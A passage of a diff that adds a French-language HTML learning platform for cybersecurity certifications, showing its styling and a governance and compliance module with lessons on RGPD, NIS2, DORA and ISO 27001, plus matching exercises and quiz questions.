@@ -1,0 +1,966 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Parcours Cyber</title>
+<meta name="claude:search" content="Plateforme interactive d'apprentissage de la cybersécurité, du niveau débutant au niveau avancé, alignée sur les certifications Security+, ISO 27001 Foundation et Lead Implementer, CISSP, CEH, NIS2 et DORA. On choisit une certification, on suit sa ligne de thèmes comme sur un plan de métro, on lit les cours leçon par leçon, on fait des exercices, des quiz et des examens blancs. Thèmes de la gouvernance au SOC, avec un module OWASP complet et un glossaire des sigles. Style carte topographique bleu clair, ivoire et magenta.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Overpass:wght@400;600;800&display=swap" rel="stylesheet">
+<style>
+/* VOICE: un guide de montagne patient : direct, rassurant, précis
+   IDEA: une carte de randonnée : chaque certification est un itinéraire balisé à travers les thèmes
+   PICTURE: la ligne d'itinéraire de la certification choisie, avec ses étapes qui se remplissent au fil des cours
+   COLOUR and TYPE: mer #bfe3ee, terre #fbfbf2, courbes brunes #a8551b, encre #13242e, balise magenta #d6127e ; nuit #0d1c24 ; Overpass 800 + Overpass
+   LAYOUT: barre d'en-tête et menu des thèmes en ruban ; accueil = carte + itinéraire ; leçons en colonne de lecture avec sommaire latéral */
+:root{color-scheme:light dark;--sea:light-dark(#bfe3ee,#11303d);--land:light-dark(#fbfbf2,#0d1c24);--paper:light-dark(#ffffff,#14293a);--ink:light-dark(#13242e,#e6eff2);--mute:light-dark(#4b5e68,#9fb5bf);--brown:light-dark(#a8551b,#e0965c);--mag:light-dark(#d6127e,#ff5aa8);--line:light-dark(#dcd8c4,#27485a);--ok:light-dark(#1d7a4c,#5fd394);--bad:light-dark(#c0142a,#ff6b7a)}
+:root[data-theme=light]{color-scheme:light}:root[data-theme=dark]{color-scheme:dark}
+*{box-sizing:border-box;min-width:0}
+html{scroll-padding-top:130px}
+body{margin:0;background:var(--land);color:var(--ink);font:17px/1.6 Overpass,system-ui,sans-serif;overflow-x:clip}
+h1,h2,h3{font-weight:800;line-height:1.08;text-wrap:balance;margin:0}
+button,input,select,textarea{font:inherit;color:inherit}
+:focus-visible{outline:3px solid var(--mag);outline-offset:2px}
+a{color:inherit}
+@media (prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important;scroll-behavior:auto!important}}
+</style>
+</head>
+<body>
+
+<style>
+.bar{position:sticky;top:0;z-index:20;background:var(--land);box-shadow:0 1px 0 var(--line)}
+.top{display:flex;align-items:center;gap:10px 18px;flex-wrap:wrap;padding:10px max(3vw,14px);background:light-dark(#13242e,#07121a);color:#fbfbf2}
+.brand{display:flex;align-items:center;gap:10px;text-decoration:none;font-weight:800;font-size:20px;white-space:nowrap}
+.mark{width:26px;height:26px;border-radius:50%;border:3px solid #fbfbf2;position:relative;flex:none}
+.mark::after{content:"";position:absolute;inset:5px;border-radius:50%;background:var(--mag)}
+.tl{display:flex;gap:4px}
+.tl a{text-decoration:none;padding:8px 12px;border-radius:8px;min-height:44px;display:flex;align-items:center;font-weight:600;font-size:15px}
+.tl a:hover,.tl a[aria-current=page]{background:rgba(251,251,242,.16)}
+.srch{flex:1 1 200px;max-width:360px;margin-left:auto}
+.srch input{width:100%;min-height:44px;border-radius:22px;border:0;background:rgba(251,251,242,.14);color:#fbfbf2;padding:8px 16px;font-size:16px}
+.srch input::placeholder{color:rgba(251,251,242,.7)}
+.pill{font-size:14px;font-weight:600;white-space:nowrap;padding:6px 12px;border-radius:16px;background:var(--mag);color:#fff}
+.menu{display:flex;gap:6px;overflow-x:auto;padding:8px max(3vw,14px);scrollbar-width:thin}
+.menu a{flex:none;display:flex;align-items:center;gap:8px;text-decoration:none;padding:6px 12px 6px 6px;border-radius:22px;min-height:44px;font-size:15px;font-weight:600;border:1.5px solid transparent}
+.menu a:hover{border-color:var(--line)}
+.menu a[aria-current=page]{background:var(--ink);color:var(--land)}
+.ring{width:28px;height:28px;border-radius:50%;flex:none;display:grid;place-items:center;background:conic-gradient(var(--mag) calc(var(--p)*1%),var(--line) 0)}
+.ring::after{content:"";width:18px;height:18px;border-radius:50%;background:var(--land)}
+.menu a[aria-current=page] .ring::after{background:var(--ink)}
+@media(max-width:520px){.pill{display:none}}
+@media(max-width:700px){.bar{position:static}.tl a{padding:8px}.srch{order:5;flex-basis:100%;max-width:none}html{scroll-padding-top:16px}}
+</style>
+<div class="bar">
+<header class="top">
+  <a class="brand" href="#accueil"><span class="mark"></span>Parcours Cyber</a>
+  <nav class="tl" aria-label="Sections"><a href="#accueil" data-k="accueil">Carte</a><a href="#glossaire" data-k="glossaire">Glossaire</a></nav>
+  <label class="srch"><span style="position:absolute;left:-9999px">Rechercher</span><input id="q" type="search" placeholder="Rechercher : DORA, Kerberos, A05, RTO..." autocomplete="off"></label>
+  <span class="pill" id="pill">0 %</span>
+</header>
+<nav class="menu" id="menu" aria-label="Thèmes"></nav>
+</div>
+
+<style>
+main{min-height:70vh}
+.band{padding:clamp(26px,4vw,56px) max(4vw,16px)}
+.in{max-width:1240px;margin:0 auto}
+.hero{background-color:var(--sea);background-image:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='480' height='320' viewBox='0 0 480 320'%3E%3Cg fill='none' stroke='%23a8551b' stroke-opacity='.16' stroke-width='1.4'%3E%3Cpath d='M-20 60 C80 20 160 110 260 70 S420 10 500 60'/%3E%3Cpath d='M-20 100 C90 60 170 150 270 110 S430 50 500 100'/%3E%3Cpath d='M-20 140 C100 100 180 190 280 150 S440 90 500 140'/%3E%3Cpath d='M-20 230 C70 200 150 280 250 240 S410 190 500 235'/%3E%3Cpath d='M-20 270 C80 240 160 320 260 280 S420 230 500 275'/%3E%3C/g%3E%3C/svg%3E")}
+.hero h1{font-size:clamp(34px,5vw,54px);max-width:20ch}
+.lead{font-size:18px;color:var(--mute);max-width:62ch;margin:12px 0 0}
+.hero .lead{color:color-mix(in srgb,var(--ink) 78%,transparent)}
+.chips{display:flex;flex-wrap:wrap;gap:8px;margin:22px 0 16px}
+.chip{min-height:44px;padding:8px 16px;border-radius:22px;border:2px solid var(--ink);background:transparent;cursor:pointer;font-weight:600;font-size:15px;display:inline-flex;align-items:center;gap:8px}
+.chip i{width:12px;height:12px;border-radius:50%;background:var(--c,var(--mag))}
+.chip[aria-pressed=true]{background:var(--ink);color:var(--land)}
+.route{background:var(--paper);border-radius:16px;padding:18px 0 8px;box-shadow:0 18px 40px -26px #0b2230}
+.route h2{font-size:20px;padding:0 22px}
+.route .sub{padding:2px 22px 0;color:var(--mute);font-size:15px}
+.line{display:flex;overflow-x:auto;scroll-snap-type:x mandatory;padding:16px 10px 12px;scrollbar-width:thin}
+.st{flex:0 0 148px;scroll-snap-align:start;position:relative;text-align:center;text-decoration:none;padding:0 6px 6px;border-radius:10px}
+.st::before{content:"";position:absolute;top:16px;left:0;right:0;height:7px;background:var(--c)}
+.st:first-child::before{left:50%}.st:last-child::before{right:50%}
+.st .dot{position:relative;z-index:1;width:38px;height:38px;margin:0 auto 8px;border-radius:50%;border:6px solid var(--c);background:conic-gradient(var(--c) calc(var(--p)*1%),var(--paper) 0)}
+.st b{display:block;font-size:15px;line-height:1.25}
+.st small{display:block;color:var(--mute);font-size:13px;margin-top:3px}
+.st:hover b{text-decoration:underline}
+.st.next .dot{box-shadow:0 0 0 5px color-mix(in srgb,var(--c) 30%,transparent)}
+.row{display:flex;flex-wrap:wrap;gap:10px;align-items:center}
+.btn{display:inline-flex;align-items:center;justify-content:center;gap:8px;min-height:46px;padding:10px 20px;border-radius:23px;border:2px solid var(--ink);background:var(--ink);color:var(--land);font-weight:700;cursor:pointer;text-decoration:none;font-size:16px}
+.btn.alt{background:transparent;color:var(--ink)}
+.btn.mag{background:var(--mag);border-color:var(--mag);color:#fff}
+.btn:disabled{opacity:.5;cursor:default}
+.cert{display:grid;grid-template-columns:minmax(0,1.1fr) minmax(0,1fr);gap:28px;margin-top:26px}
+.facts{margin:0;padding-left:1.1em}.facts li{margin:6px 0}
+.dom{display:grid;gap:9px}
+.dom div{display:grid;grid-template-columns:minmax(0,1fr) 44px;gap:4px 10px;font-size:15px}
+.dom span.b{grid-column:1/-1;height:9px;border-radius:5px;background:var(--line);overflow:hidden}
+.dom span.b i{display:block;height:100%;background:var(--c)}
+.dom em{font-style:normal;text-align:right;font-weight:700;white-space:nowrap}
+.note{color:var(--mute);font-size:14px}
+@media(max-width:820px){.cert{grid-template-columns:minmax(0,1fr)}}
+</style>
+<main id="app" tabindex="-1"></main>
+
+<style>
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(250px,1fr));gap:14px;margin-top:18px}
+.card{background:var(--paper);border:1px solid var(--line);border-radius:14px;padding:18px;text-decoration:none;display:flex;flex-direction:column;gap:8px;transition:transform .15s,box-shadow .15s}
+.card:hover{transform:translateY(-2px);box-shadow:0 12px 28px -18px #0b2230}
+.card h3{font-size:19px}.card p{margin:0;color:var(--mute);font-size:15px;flex:1}
+.meter{height:7px;border-radius:4px;background:var(--line);overflow:hidden}.meter i{display:block;height:100%;background:var(--mag)}
+.crumb{font-size:14px;color:var(--mute);margin-bottom:10px}.crumb a{color:var(--mute)}
+.th{background:var(--sea)}
+.th h1{font-size:clamp(32px,4.4vw,48px)}
+.tags{display:flex;flex-wrap:wrap;gap:6px;margin-top:14px}
+.tag{font-size:13px;font-weight:600;padding:3px 10px;border-radius:12px;background:var(--paper);border:1.5px solid var(--c,var(--line));white-space:nowrap}
+.lv{font-size:13px;font-weight:700;padding:3px 10px;border-radius:12px;white-space:nowrap;border:1.5px solid var(--ink)}
+.l0{background:var(--sea);border-color:var(--sea)}.l1{background:transparent}.l2{background:var(--ink);color:var(--land)}
+.les{list-style:none;margin:16px 0 0;padding:0;display:grid;gap:8px}
+.les a{display:grid;grid-template-columns:auto minmax(0,1fr) auto;gap:12px;align-items:center;background:var(--paper);border:1px solid var(--line);border-radius:12px;padding:12px 16px;min-height:58px;text-decoration:none}
+.les a:hover{border-color:var(--ink)}
+.les strong{font-size:17px}
+.les small{color:var(--mute);font-size:13px;white-space:nowrap}
+.les .ok{color:var(--ok);font-weight:700}
+@media(max-width:560px){.les a{grid-template-columns:minmax(0,1fr) auto}.les .lv{grid-column:1/-1;justify-self:start}}
+h2.sec{font-size:26px;margin:40px 0 4px}
+</style>
+
+<style>
+.read{display:grid;grid-template-columns:260px minmax(0,1fr);gap:40px;max-width:1180px;margin:0 auto;padding:clamp(22px,3.5vw,48px) max(4vw,16px) 64px}
+.toc{position:sticky;top:130px;align-self:start;max-height:calc(100vh - 150px);overflow:auto}
+.toc p{font-size:13px;color:var(--mute);margin:0 0 8px;font-weight:600}
+.toc a{display:flex;gap:8px;align-items:flex-start;text-decoration:none;padding:8px 10px;border-radius:8px;font-size:15px;line-height:1.35;min-height:44px}
+.toc a:hover{background:var(--paper)}
+.toc a[aria-current=true]{background:var(--ink);color:var(--land)}
+.toc a span.d{flex:none;width:10px;height:10px;border-radius:50%;border:2px solid currentColor;margin-top:4px}
+.toc a span.d.on{background:var(--mag);border-color:var(--mag)}
+.art{max-width:72ch}
+.art h1{font-size:clamp(30px,4vw,44px);margin:10px 0 6px}
+.prose{font-size:18px}
+.prose ul,.prose ol{padding-left:1.25em}.prose li{margin:6px 0}
+.prose code{font-family:ui-monospace,Menlo,Consolas,monospace;font-size:.88em;background:var(--paper);border:1px solid var(--line);padding:1px 5px;border-radius:5px;overflow-wrap:anywhere}
+.kv{display:grid;grid-template-columns:minmax(0,11em) minmax(0,1fr);gap:8px 18px;margin:16px 0}
+.kv dt{font-weight:800}.kv dd{margin:0}
+.box{border-radius:12px;padding:14px 18px;margin:20px 0;background:var(--paper);border-left:6px solid var(--brown)}
+.box.ex{border-left-color:var(--mag)}
+.box strong{display:block;margin-bottom:2px}
+.pager{display:flex;flex-wrap:wrap;gap:10px;justify-content:space-between;margin-top:30px;padding-top:20px;border-top:1px solid var(--line)}
+.prog{height:4px;background:var(--line);border-radius:2px;margin-top:14px;overflow:hidden}.prog i{display:block;height:100%;background:var(--mag)}
+@media(max-width:900px){.read{grid-template-columns:minmax(0,1fr)}.toc{display:none}}
+@media(max-width:600px){.kv{grid-template-columns:minmax(0,1fr)}.kv dd{margin-bottom:8px}.prose{font-size:17px}}
+</style>
+
+<style>
+.qwrap{max-width:780px;margin:0 auto;padding:clamp(22px,3.5vw,48px) max(4vw,16px) 64px}
+.qhead{display:flex;justify-content:space-between;gap:12px;flex-wrap:wrap;align-items:baseline}
+.qhead h1{font-size:clamp(24px,3vw,32px)}
+.qcard{background:var(--paper);border-radius:18px;padding:clamp(18px,3vw,30px);margin-top:18px;box-shadow:0 18px 40px -28px #0b2230}
+.qq{font-size:21px;font-weight:700;line-height:1.35;margin:10px 0 18px}
+.opts{display:grid;gap:10px}
+.opt{display:grid;grid-template-columns:32px minmax(0,1fr);gap:10px;align-items:center;text-align:left;min-height:52px;padding:10px 14px;border-radius:12px;border:2px solid var(--line);background:var(--land);cursor:pointer;font-size:17px}
+.opt kbd{display:grid;place-items:center;width:28px;height:28px;border-radius:7px;background:var(--paper);border:1.5px solid var(--line);font:700 14px Overpass,sans-serif}
+.opt:hover:not(:disabled){border-color:var(--ink)}
+.opt.good{border-color:var(--ok);background:color-mix(in srgb,var(--ok) 13%,var(--land))}
+.opt.bad{border-color:var(--bad);background:color-mix(in srgb,var(--bad) 11%,var(--land))}
+.opt:disabled{cursor:default}
+.fb{margin-top:16px;padding:12px 16px;border-radius:10px;background:var(--land)}
+.fb.g{border-left:5px solid var(--ok)}.fb.r{border-left:5px solid var(--bad)}
+.big{font:800 clamp(48px,9vw,84px)/1 Overpass,sans-serif}
+.miss{list-style:none;padding:0;display:grid;gap:10px;margin-top:14px}
+.miss li{background:var(--land);border-radius:10px;padding:12px 14px;font-size:15px}
+</style>
+
+<style>
+.ex{background:var(--paper);border:1px solid var(--line);border-radius:16px;padding:clamp(16px,2.6vw,26px);margin-top:16px}
+.ex h3{font-size:21px}
+.ex .note{margin:4px 0 14px}
+.mrow{display:grid;grid-template-columns:minmax(0,1fr) minmax(0,15em) 26px;gap:10px;align-items:center;background:var(--land);border-radius:10px;padding:10px 12px;margin-bottom:8px;border:2px solid transparent}
+.mrow.ok{border-color:var(--ok)}.mrow.ko{border-color:var(--bad)}
+.mrow .mk{font-weight:800;text-align:center}
+select,input[type=text],input[type=number]{min-height:44px;border-radius:10px;border:1.5px solid var(--line);background:var(--paper);padding:8px 10px;font-size:16px;width:100%}
+.res{font-weight:700;margin-top:12px;min-height:1.6em}
+@media(max-width:600px){.mrow{grid-template-columns:minmax(0,1fr) 26px}.mrow select{grid-row:2;grid-column:1/-1}}
+.two{display:grid;grid-template-columns:repeat(auto-fit,minmax(260px,1fr));gap:16px}
+.pane{background:var(--land);border-radius:12px;padding:16px}
+.out{font-family:ui-monospace,Menlo,Consolas,monospace;font-size:14px;background:var(--paper);border:1px solid var(--line);padding:10px;border-radius:8px;overflow-wrap:anywhere;min-height:44px;margin-top:8px}
+input[type=range]{width:100%;accent-color:var(--mag);min-height:44px}
+.mx{display:grid;grid-template-columns:auto repeat(4,minmax(0,1fr));gap:4px;max-width:480px;margin:6px 0 10px;font-size:13px}
+.mx div{aspect-ratio:1.6;border-radius:6px;display:grid;place-items:center}
+.mx .ax{aspect-ratio:auto;color:var(--mute);padding-right:6px;place-items:center end}
+.mx .cur{outline:3px solid var(--ink);outline-offset:-3px;font-weight:800}
+.kpi{font:800 clamp(26px,4vw,38px)/1.1 Overpass,sans-serif;white-space:nowrap}
+label.f{display:block;font-size:14px;font-weight:600;margin-bottom:10px}
+</style>
+
+<style>
+.glo{display:grid;gap:0;margin-top:16px;background:var(--paper);border-radius:14px;border:1px solid var(--line)}
+.glo div{display:grid;grid-template-columns:minmax(0,12em) minmax(0,1fr);gap:14px;padding:11px 18px;border-top:1px solid var(--line)}
+.glo div:first-child{border-top:0}
+.glo dt{font-weight:800}.glo dd{margin:0}
+@media(max-width:560px){.glo div{grid-template-columns:minmax(0,1fr);gap:2px}}
+footer{background:var(--ink);color:var(--land);padding:30px max(4vw,16px);font-size:14px}
+footer .in{display:grid;gap:10px}
+footer .links{display:flex;flex-wrap:wrap;gap:6px 18px}
+footer a{color:var(--land)}
+</style>
+
+<footer>
+  <div class="in">
+  <strong style="font-size:16px">Textes et référentiels officiels</strong>
+  <div class="links">
+    <a href="https://eur-lex.europa.eu/eli/dir/2022/2555/oj">Directive NIS2</a>
+    <a href="https://eur-lex.europa.eu/eli/reg/2022/2554/oj">Règlement DORA</a>
+    <a href="https://eur-lex.europa.eu/eli/reg/2016/679/oj">RGPD</a>
+    <a href="https://cyber.gouv.fr">ANSSI</a>
+    <a href="https://www.cnil.fr">CNIL</a>
+    <a href="https://www.iso.org/standard/27001">ISO/IEC 27001</a>
+    <a href="https://owasp.org/Top10/2025/">OWASP Top 10:2025</a>
+    <a href="https://owasp.org/API-Security/">OWASP API Security</a>
+    <a href="https://attack.mitre.org">MITRE ATT&amp;CK</a>
+    <a href="https://www.comptia.org/en/certifications/security/">CompTIA Security+</a>
+    <a href="https://www.isc2.org/certifications/cissp">ISC2 CISSP</a>
+    <a href="https://www.eccouncil.org/train-certify/certified-ethical-hacker-ceh/">EC-Council CEH</a>
+  </div>
+  <p style="margin:0;opacity:.8">Contenus vérifiés en décembre 2026. Les programmes d'examen et la réglementation évoluent : confirmez toujours sur les sites officiels avant de réserver un examen. Votre progression reste dans ce navigateur.</p>
+  </div>
+</footer>
+
+<script>
+(window.PC=window.PC||{T:[]}).T.push(
+{id:`gouvernance`,n:`Gouvernance et conformité`,s:`Rôles, politiques, RGPD, référentiels et pilotage : le socle de tout programme de sécurité.`,
+L:[
+{l:0,t:`Pourquoi parler de gouvernance ?`,b:`<p>La cybersécurité n'est pas qu'une affaire de pare-feu. La <strong>gouvernance</strong> fixe le cadre : qui décide, quels risques on accepte, quels moyens on y met, et comment on vérifie que c'est fait.</p><ul><li><strong>La direction</strong> est responsable en dernier ressort : elle valide la stratégie, les budgets et les risques acceptés.</li><li><strong>Le RSSI</strong> (CISO) pilote la stratégie de sécurité et conseille la direction.</li><li><strong>Le DPO</strong> veille au respect du RGPD, en toute indépendance.</li><li><strong>Le comité de sécurité</strong> (ou comité des risques) arbitre les priorités.</li><li><strong>La DSI et les équipes techniques</strong> mettent en œuvre les mesures.</li></ul><p>Le document de référence interne est la <strong>PSSI</strong> (politique de sécurité des systèmes d'information).</p>`,k:`La gouvernance répond à « qui décide et qui est responsable ? ». La technique répond à « comment on protège ? ».`,x:`Dans les questions de type CISSP, la réponse « managériale » (impliquer la direction, suivre la politique) l'emporte souvent sur la réponse purement technique.`},
+{l:0,t:`Directive, règlement, norme : quelle différence ?`,b:`<dl class="kv"><dt>Règlement européen</dt><dd>S'applique directement dans tous les États membres. Exemples : RGPD, DORA, Cyber Resilience Act.</dd><dt>Directive européenne</dt><dd>Fixe des objectifs que chaque État doit <strong>transposer</strong> dans sa loi. Exemple : NIS2.</dd><dt>Loi nationale</dt><dd>Exemple : Code pénal, articles 323-1 et suivants (atteintes aux systèmes de traitement automatisé de données, issus de la loi Godfrain de 1988).</dd><dt>Norme</dt><dd>Référentiel volontaire et souvent certifiable : ISO/IEC 27001.</dd><dt>Référentiel / cadre</dt><dd>Bonnes pratiques non certifiables en elles-mêmes : NIST CSF, CIS Controls, guides ANSSI.</dd></dl>`,k:`Règlement = applicable tel quel. Directive = à transposer. Norme = volontaire, mais excellente preuve de sérieux.`},
+{l:0,t:`Panorama des textes et référentiels`,b:`<dl class="kv"><dt>NIS2</dt><dd>Cybersécurité des entités essentielles et importantes de 18 secteurs.</dd><dt>DORA</dt><dd>Résilience opérationnelle numérique du secteur financier.</dd><dt>RGPD</dt><dd>Protection des données personnelles.</dd><dt>ISO/IEC 27001</dt><dd>Système de management de la sécurité de l'information (SMSI).</dd><dt>PCI DSS</dt><dd>Norme du secteur des cartes de paiement (version 4.0 en vigueur).</dd><dt>HDS</dt><dd>Certification française des hébergeurs de données de santé.</dd><dt>LPM / OIV</dt><dd>Règles de sécurité imposées en France aux opérateurs d'importance vitale.</dd><dt>SecNumCloud</dt><dd>Qualification ANSSI des offres cloud de confiance.</dd></dl>`,k:`NIS2 et DORA protègent des services, le RGPD protège des personnes, ISO 27001 fournit la méthode.`},
+{l:1,t:`La pyramide documentaire`,b:`<dl class="kv"><dt>Politique</dt><dd>Intention et règles de haut niveau, approuvées par la direction, obligatoires. Exemple : PSSI.</dd><dt>Standard (norme interne)</dt><dd>Exigence précise et obligatoire. Exemple : « AES-256 pour les données au repos ».</dd><dt>Procédure</dt><dd>Étapes détaillées pour réaliser une tâche. Exemple : procédure de création de compte.</dd><dt>Ligne directrice (guideline)</dt><dd>Recommandation, non obligatoire.</dd><dt>Baseline</dt><dd>Niveau minimal de configuration sécurisée pour un type de système.</dd></dl><p>Politiques fréquentes : charte d'utilisation (AUP), classification de l'information, mots de passe, BYOD, gestion des incidents, gestion des changements, continuité, cycle de développement sécurisé (SDLC), télétravail.</p>`,k:`Politique = pourquoi et quoi. Procédure = comment. Guideline = conseil.`,x:`Question classique Security+ et CISSP : distinguer un standard (obligatoire) d'une guideline (recommandée).`},
+{l:1,t:`Le RGPD vu par la sécurité`,b:`<p><strong>Règlement (UE) 2016/679</strong>, applicable depuis le 25 mai 2018. Autorité française : la <strong>CNIL</strong>.</p><ul><li><strong>Principes (art. 5)</strong> : licéité, loyauté, transparence ; limitation des finalités ; minimisation ; exactitude ; limitation de la conservation ; intégrité et confidentialité ; responsabilité (accountability).</li><li><strong>Bases légales (art. 6)</strong> : consentement, contrat, obligation légale, intérêts vitaux, mission d'intérêt public, intérêt légitime.</li><li><strong>Droits</strong> : accès, rectification, effacement, limitation, portabilité, opposition, ne pas faire l'objet d'une décision entièrement automatisée.</li><li><strong>Art. 25</strong> : protection des données dès la conception et par défaut.</li><li><strong>Art. 30</strong> : registre des activités de traitement.</li><li><strong>Art. 32</strong> : sécurité adaptée au risque (pseudonymisation, chiffrement, résilience, tests).</li><li><strong>Art. 33</strong> : violation notifiée à la CNIL sous <strong>72 h</strong> si risque pour les personnes.</li><li><strong>Art. 34</strong> : information des personnes si risque <strong>élevé</strong>.</li><li><strong>Art. 35</strong> : analyse d'impact (AIPD) pour les traitements à risque élevé.</li><li><strong>Transferts hors UE</strong> : décision d'adéquation, clauses contractuelles types, règles d'entreprise contraignantes.</li><li><strong>Sanctions</strong> : jusqu'à 20 M€ ou 4 % du CA mondial.</li></ul>`,k:`Toute violation se documente dans un registre interne, même quand elle n'est pas notifiée.`},
+{l:1,t:`Les rôles autour des données`,b:`<dl class="kv"><dt>Responsable de traitement</dt><dd>Détermine les finalités et les moyens du traitement (data controller).</dd><dt>Sous-traitant</dt><dd>Traite les données pour le compte du responsable (data processor). Un contrat (art. 28) est obligatoire.</dd><dt>Propriétaire de la donnée</dt><dd>Responsable métier qui classe la donnée et décide des accès (data owner).</dd><dt>Dépositaire</dt><dd>Gère la donnée au quotidien : sauvegarde, stockage, droits techniques (custodian).</dd><dt>Personne concernée</dt><dd>La personne à qui se rapportent les données (data subject).</dd></dl><p><strong>Classification</strong> courante : public, interne, confidentiel, secret (ou restreint). <strong>États de la donnée</strong> : au repos, en transit, en cours d'utilisation. <strong>Souveraineté</strong> : la donnée est soumise aux lois du pays où elle est stockée.</p>`,k:`Le propriétaire décide, le dépositaire exécute.`,x:`Très présent en Security+ (domaine 5) et CISSP (domaine 2, Asset Security).`},
+{l:1,t:`Diligence, éthique et cadre légal`,b:`<ul><li><strong>Due care</strong> (prudence raisonnable) : faire ce qu'une personne raisonnable ferait (appliquer les mesures).</li><li><strong>Due diligence</strong> (vigilance) : vérifier, rechercher, contrôler en continu (s'informer, auditer).</li><li><strong>Code d'éthique ISC2</strong>, quatre canons : protéger la société, le bien commun et l'infrastructure ; agir honorablement, honnêtement, justement, de façon responsable et légale ; fournir un service diligent et compétent ; faire progresser et protéger la profession.</li><li><strong>Code pénal français</strong> : l'accès ou le maintien frauduleux dans un système (art. 323-1), l'entrave à son fonctionnement (323-2) et l'introduction ou la modification frauduleuse de données (323-3) sont des délits.</li><li><strong>Propriété intellectuelle</strong> : droit d'auteur, brevets, marques, secrets d'affaires.</li></ul>`,k:`Un test d'intrusion sans autorisation écrite est une infraction pénale.`,x:`CISSP : en cas de conflit entre canons, on suit l'ordre de priorité (la société d'abord).`},
+{l:1,t:`Référentiels de bonnes pratiques`,b:`<ul><li><strong>NIST Cybersecurity Framework 2.0</strong> (2024) : six fonctions, Gouverner, Identifier, Protéger, Détecter, Répondre, Rétablir.</li><li><strong>CIS Controls v8</strong> : 18 contrôles priorisés en groupes de mise en œuvre (IG1, IG2, IG3).</li><li><strong>COBIT</strong> : gouvernance des systèmes d'information.</li><li><strong>SOC 2</strong> : rapport d'audit américain sur les contrôles d'un prestataire (type 1 à une date, type 2 sur une période).</li><li><strong>Guide d'hygiène informatique de l'ANSSI</strong> : 42 mesures de base.</li></ul>`,k:`Un référentiel donne un langage commun pour mesurer sa maturité et dialoguer avec les auditeurs.`},
+{l:2,t:`Articuler les textes : un seul incident, plusieurs obligations`,b:`<p>Un même incident peut déclencher plusieurs notifications : un rançongiciel chez un hôpital avec vol de dossiers patients concerne NIS2 (ANSSI) et le RGPD (CNIL).</p><ul><li><strong>Lex specialis</strong> : pour les entités financières, DORA prime sur NIS2 pour la gestion des risques TIC et la notification des incidents.</li><li><strong>ISO 27001 comme socle</strong> : un SMSI couvre une grande partie de l'article 21 de NIS2 et du pilier 1 de DORA, sans valoir conformité automatique.</li><li><strong>Matrice de conformité unifiée</strong> : une ligne par exigence, des colonnes par texte, la mesure, le responsable et la preuve. On teste une fois, on prouve plusieurs fois.</li><li><strong>Procédure de notification unique</strong> : un arbre de décision identifie dès la qualification toutes les autorités à prévenir et les délais.</li></ul>`,k:`Mutualiser les contrôles et les preuves évite trois programmes de conformité parallèles.`},
+{l:2,t:`Piloter : indicateurs, audits, tiers`,b:`<ul><li><strong>Trois lignes de maîtrise</strong> : opérationnels (1re), risques et conformité (2e), audit interne (3e).</li><li><strong>KPI / KRI</strong> : correctifs critiques appliqués sous 30 jours, couverture MFA, taux de clic au phishing, délai moyen de détection, sauvegardes testées.</li><li><strong>Audits</strong> : internes, externes, réglementaires ; attestations ; auto-évaluations.</li><li><strong>Accords avec les tiers</strong> : SLA (niveaux de service), MSA (contrat-cadre), SOW (énoncé des travaux), NDA (confidentialité), MOU/MOA (protocole d'accord), BPA (accord de partenariat), droit d'audit, clauses de sortie.</li><li><strong>Sensibilisation</strong> : campagnes de phishing simulé, formation à l'arrivée, rappels réguliers, mesure des résultats.</li></ul>`,k:`Ce qui ne se mesure pas ne se pilote pas, et ce qui n'est pas documenté n'existe pas pour un auditeur.`,x:`Security+ demande de reconnaître chaque type d'accord : SLA, MOU, MSA, SOW, NDA, BPA.`},
+{l:2,t:`Textes à surveiller`,b:`<ul><li><strong>Cyber Resilience Act</strong> (règlement (UE) 2024/2847) : sécurité des produits comportant des éléments numériques. Signalement des vulnérabilités exploitées à partir du 11 septembre 2026, application complète le 11 décembre 2027.</li><li><strong>Directive REC</strong> (2022/2557) : résilience des entités critiques, au-delà du cyber.</li><li><strong>Règlement sur l'IA</strong> (2024/1689) : obligations échelonnées selon le niveau de risque des systèmes.</li><li><strong>France</strong> : projet de loi Résilience (NIS2, REC, DORA), adopté en première lecture à l'Assemblée nationale le 17 novembre 2026.</li></ul>`,k:`Une veille réglementaire structurée fait partie du rôle du RSSI.`}],
+X:[{ty:`match`,t:`Horloge des notifications`,i:`Associez chaque obligation au bon délai.`,o:[`4 h après classification`,`24 h`,`72 h`,`1 mois`],it:[[`NIS2 : alerte précoce à l'autorité`,1],[`NIS2 : notification de l'incident`,2],[`NIS2 : rapport final`,3],[`RGPD : notification de la violation à la CNIL`,2],[`DORA : notification initiale d'un incident TIC majeur`,0],[`DORA : rapport final`,3]]},
+{ty:`match`,t:`La pyramide documentaire`,i:`Classez chaque document.`,o:[`Politique`,`Standard`,`Procédure`,`Ligne directrice`],it:[[`« La direction s'engage à protéger l'information de l'entreprise »`,0],[`« Les mots de passe font au moins 14 caractères »`,1],[`« Étape 1 : ouvrir la console AD. Étape 2 : ... »`,2],[`« Il est conseillé de verrouiller sa session en quittant son poste »`,3],[`« Tous les portables sont chiffrés avec BitLocker »`,1]]},
+{ty:`match`,t:`Quel texte s'applique ?`,i:`Choisissez le texte principal en jeu.`,o:[`NIS2`,`DORA`,`ISO 27001`,`RGPD`],it:[[`Une mutuelle doit tenir un registre de tous ses contrats avec des prestataires informatiques`,1],[`Une PME veut un certificat reconnu par ses clients internationaux`,2],[`Une association perd une clé USB non chiffrée avec la liste de ses adhérents`,3],[`Un gestionnaire d'eau potable de 300 salariés doit appliquer des mesures minimales de sécurité`,0],[`Une banque doit réaliser un test d'intrusion fondé sur la menace tous les 3 ans`,1]]}],
+Q:[
+{l:0,q:`Quelle est la différence entre une directive et un règlement européen ?`,o:[`Aucune`,`La directive doit être transposée, le règlement s'applique directement`,`Le règlement est facultatif`,`La directive ne concerne que le secteur public`],a:1,e:`NIS2 est une directive, DORA et le RGPD sont des règlements.`},
+{l:0,q:`Qui est responsable en dernier ressort de la sécurité de l'organisation ?`,o:[`Le technicien réseau`,`Le RSSI seul`,`La direction`,`Le prestataire d'infogérance`],a:2,e:`La direction porte la responsabilité ; NIS2 et DORA l'écrivent explicitement.`},
